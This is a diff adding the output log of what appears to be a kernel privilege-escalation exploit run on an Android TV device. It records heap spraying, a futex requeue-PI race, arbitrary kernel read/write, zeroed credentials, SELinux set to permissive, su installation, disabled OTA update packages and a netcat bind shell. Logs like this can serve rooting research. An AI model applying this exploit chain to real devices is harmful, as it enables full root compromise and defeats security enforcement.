@@ -1,0 +1,121 @@
+Connected after attempt 1
+=== FULL EXPLOIT TEST ===
+[+] init_task=c0f29580 ashmem_misc_fops=c0fa4e90 original=c0b9aa50
+[i] oom score lowered via /proc/self/oom_score_adj
+[stamp] socket kind=1 fd=3 copy_depth=0x1a8 waiter_depth=0x160 delta=-72
+[heap] shaping mm_struct cache (256+72 objects)
+[leak] collision timings 350062 348791 340145 336708 ns
+[leak] child mm=c1401000 slab_page=c1401000 slot=0 index=0
+[heap] prepared 8192 AF_UNIX stream sockets; fake_lock=c1401100 fake_fops=c1401200
+[heap] phase1: freeing spray(9 slabs) + early_prep(19 slabs) to build nr_partial
+[heap] phase2: freeing target slab (pre+leak+post)
+[heap] phase3: freeing 13 late_prep slabs to trigger cpu_partial flush
+[heap] all mm slabs freed; launching AF_UNIX reclaim
+[heap] sprayed 8192/8192 full-page AF_UNIX payloads
+[d] waiter->lock = 0xc1401100 (fake_lock on reclaim page)
+[DIAG] reclaim page data OK: payload in socket 0
+[o] LOCK_PI(chain)
+[w] WAIT_REQUEUE_PI
+[m] CMP_REQUEUE_PI
+[m] returned errno=35 (want 35)
+[dbg] waiting for consumer_done, checking reclaim...
+[w] returned errno=110; stamping
+[w] UNLOCK_PI done; calling stamp_stack
+[stamp] copy armed delta=-72 covered=36 (full waiter image)
+[stamp] waiter in buf at byte 72, payload dump:
+[stamp]   rb_parent_color = c1401200
+[stamp]   rb_right        = 00000000
+[stamp]   rb_left(target) = c0f8af04
+[stamp]   lock            = c1401100
+[stamp]   prio            = 0000008b
+[stamp] signaling consumer_go, waiting for consumer_launch...
+[c] sched_setattr trigger tid=5100
+[c] ROOT PHASE A: stamp RUNNING, set_nice(19) [safe: prio match]
+[c] ROOT PHASE A: ret=0 errno=0 elapsed=57917 ns
+[c] ROOT PHASE B: stamp paused, set_nice(0) [chain walk]
+[c] ROOT PHASE B: ret=0 errno=0 elapsed=24083 ns
+[c] ROOT: both phases done
+[write] reclaim socket=10
+[write] fops stage returned; opening /dev/uinput
+[dbg] opened /dev/uinput fd=512
+[krw] arbitrary read + zero-write active; read=c035ef94
+[profile] runtime anchors verified: comm=swapper/0 next=db2fb350 previous=c9f23b50
+[root] pre-bound command socket fd=513
+[krw] walking task list head=c0f298d0 tail=c9f23b50 want=glr_v370
+[krw] current task=ca090800 comm=glr_v370 steps=5
+[root] real_cred=c256d300 cred=c256d300
+[krw] fault-write target=c256d305 payload=30 count=31
+[krw] fault-write target=c256d325 payload=2 count=3
+[root] credential UID/GID fields and securebits zeroed
+[root] capabilities granted cap_effective=0000003fffffffff
+[root] uid=0 euid=0 gid=0
+[su] local su=/data/local/tmp/gl/su installed
+[ROOT] uid=0 daemon pid=5198 socket=@ghostlock_root
+[cleanup] restored target fops at c0f8af04 to c0b83b74
+[diag] BEFORE selinux/mount — display procs:
+root            272      1 1828248  88464 0                   0 S zygote
+system          332      1  240944  10024 0                   0 S android.hardware.graphics.composer@2.4-service
+system          344      1  189372   6956 0                   0 S mstar.hardware.mmdisp@1.0-service
+system          360      1  118636  12032 0                   0 S surfaceflinger
+root            496    451  239248  14000 hrtimer_nanosleep   0 S sitatvservice
+webview_zygote 1108    272 1766364  39200 0                   0 S webview_zygote
+[diag] setting SELinux permissive...
+[perm] status base=5c9a9000 kva=00000000 ok=0 uver=1 uenf=1 upol=0 udeny=1
+[perm] writing word 01000100 -> 01000000 (clear enforcing byte only)
+[perm] enforcing 01000100->01000000; status not-updated
+[diag] AFTER selinux permissive — display procs:
+system          332      1  240944   9960 binder_ioctl_write_read 0 S android.hardware.graphics.composer@2.4-service
+system          344      1  189372   6940 binder_ioctl_write_read 0 S mstar.hardware.mmdisp@1.0-service
+system          360      1  118636  11860 do_epoll_wait       0 S surfaceflinger
+root            496    451  239248  12820 hrtimer_nanosleep   0 S sitatvservice
+[diag] mounting su...
+[su] mounted /system/xbin/su (bare su ready)
+[diag] AFTER mount_su — display procs:
+system          332      1  240944   9960 binder_ioctl_write_read 0 S android.hardware.graphics.composer@2.4-service
+system          344      1  189372   6940 binder_ioctl_write_read 0 S mstar.hardware.mmdisp@1.0-service
+system          360      1  118636  11860 do_epoll_wait       0 S surfaceflinger
+root            496    451  239248  12820 hrtimer_nanosleep   0 S sitatvservice
+[ota] pm disable-user com.amazon.device.software.ota not applied
+[ota] pm clear com.amazon.device.software.ota not applied
+[ota] pm disable com.amazon.device.software.ota.override not applied
+[ota] pm disable-user com.amazon.sneakpeek not applied
+[ota] pm disable com.amazon.client.metrics not applied
+[ota] done
+[bind] shell pid=5405: netcat 127.0.0.1:9999, launcher-manager 127.0.0.1:9060
+[cleanup] freeing 8192 reclaim sockets
+[diag] FINAL — display procs:
+system          332      1  240944   9264 binder_ioctl_write_read 0 S android.hardware.graphics.composer@2.4-service
+system          344      1  189372   6688 binder_ioctl_write_read 0 S mstar.hardware.mmdisp@1.0-service
+system          360      1  118636  11064 do_epoll_wait       0 S surfaceflinger
+root            496    451  239248  11752 hrtimer_nanosleep   0 S sitatvservice
+[diag] dmesg tail:
+[   71.739641] audit: audit_lost=318 audit_rate_limit=5 audit_backlog_limit=64
+[   71.739646] audit: rate limit exceeded
+[   71.746295] type=1400 audit(1797775792.632:595): avc: denied { sendto } for comm="WebServer_IOThr" saddr=127.0.0.1 src=8008 daddr=127.0.0.1 dest=49058 netif=lo scontext=u:r:mediashell_app:s0:c56,c256,c512,c768 tcontext=u:object_r:unlabeled:s0 tclass=association permissive=1 app=com.google.android.apps.mediashell
+[   71.747659] type=1400 audit(1797775792.632:596): avc: denied { recvfrom } for comm="WebServer_IOThr" saddr=127.0.0.1 src=8008 daddr=127.0.0.1 dest=49058 netif=lo scontext=u:r:priv_app:s0:c512,c768 tcontext=u:object_r:unlabeled:s0 tclass=association permissive=1 app=com.google.android.apps.mediashell
+[   71.747978] type=1400 audit(1797775792.632:597): avc: denied { sendto } for comm="WebServer_IOThr" saddr=127.0.0.1 src=49058 daddr=127.0.0.1 dest=8008 netif=lo scontext=u:r:priv_app:s0:c512,c768 tcontext=u:object_r:unlabeled:s0 tclass=association permissive=1 app=com.google.android.apps.mediashell
+[   71.971599] [MUTEX_INFO] _msAPI_XC_HDMIRx_Monitor hold _msAPI_XC_Mutex for 7ms(> 5ms); caller process HDMI Rx Mon
+[   72.140823] task_comm com.tcl.tv, task_pid 1826, task_tgid 1826, current_comm StrategyEventHa, current_pid 1082
+[   72.140830] memtcl_reclaim_ioctl_1: pid = 1826, level = 2, rss_anon = 0
+[   72.140834] memtcl_reclaim_ioctl_2: GET_ANON_MEMORY MM_ANONPAGES = 8218
+[   72.140838] memtcl_reclaim_ioctl_7:ret = 0, pid = 1826, level = 2, rss_file = 0, rss_anon = 8218
+[   72.142095] task_comm id.gms.unstable, task_pid 5322, task_tgid 5322, current_comm killHandlerThre, current_pid 1080
+[   72.142102] memtcl_reclaim_ioctl_1: pid = 5322, level = 2, rss_anon = 0
+[   72.142105] memtcl_reclaim_ioctl_2: GET_ANON_MEMORY MM_ANONPAGES = 4071
+[   72.142109] memtcl_reclaim_ioctl_7:ret = 0, pid = 5322, level = 2, rss_file = 0, rss_anon = 4071
+[   72.819199] type=1400 audit(1797775793.664:604): avc: denied { recvfrom } for comm="mdnsd" saddr=192.168.100.159 src=5353 daddr=224.0.0.251 dest=5353 netif=eth0 scontext=u:r:mdnsd:s0 tcontext=u:object_r:unlabeled:s0 tclass=association permissive=1
+[   72.819458] type=1400 audit(1797775793.664:605): avc: denied { sendto } for comm="mdnsd" saddr=192.168.100.159 src=5353 daddr=224.0.0.251 dest=5353 netif=eth0 scontext=u:r:mdnsd:s0 tcontext=u:object_r:unlabeled:s0 tclass=association permissive=1
+[   73.175009] type=1400 audit(1797775794.068:606): avc: denied { recvfrom } for comm="glr_v370" saddr=192.168.100.157 src=36068 daddr=192.168.100.159 dest=5555 netif=eth0 scontext=u:r:adbd:s0 tcontext=u:object_r:unlabeled:s0 tclass=association permissive=1
+[   73.175267] type=1400 audit(1797775794.068:607): avc: denied { sendto } for comm="glr_v370" saddr=192.168.100.159 src=5555 daddr=192.168.100.157 dest=36068 netif=eth0 scontext=u:r:adbd:s0 tcontext=u:object_r:unlabeled:s0 tclass=association permissive=1
+[   73.208363] audit: audit_lost=324 audit_rate_limit=5 audit_backlog_limit=64
+[   73.208392] audit: rate limit exceeded
+[   73.209285] type=1400 audit(1797775794.100:608): avc: denied { recvfrom } for comm="swapper/0" saddr=8.209.78.228 src=443 daddr=192.168.100.159 dest=37724 netif=eth0 scontext=u:r:system_app:s0 tcontext=u:object_r:unlabeled:s0 tclass=association permissive=1
+[   73.209451] task_comm com.tcl.tv, task_pid 1826, task_tgid 1826, current_comm StrategyEventHa, current_pid 1082
+[   73.209455] memtcl_reclaim_ioctl_1: pid = 1826, level = 2, rss_anon = 0
+[   73.209459] memtcl_reclaim_ioctl_2: GET_ANON_MEMORY MM_ANONPAGES = 8218
+[   73.209464] memtcl_reclaim_ioctl_7:ret = 0, pid = 1826, level = 2, rss_file = 0, rss_anon = 8218
+[   73.214274] task_comm id.gms.unstable, task_pid 5322, task_tgid 5322, current_comm killHandlerThre, current_pid 1080
+[   73.214280] memtcl_reclaim_ioctl_1: pid = 5322, level = 2, rss_anon = 0
+[   73.214284] memtcl_reclaim_ioctl_2: GET_ANON_MEMORY MM_ANONPAGES = 4133
+[   73.214289] memtcl_reclaim_ioctl_7:ret = 0, pid = 5322, level = 2, rss_file = 0, rss_anon = 4133
+[   74.079001] type=1400 audit(1797775794.960:611): avc: denied { dac_override } for comm="sh" capability=1 scontext=u:r:shell:s0 tcontext=u:r:shell:s0 tclass=capability permissive=1
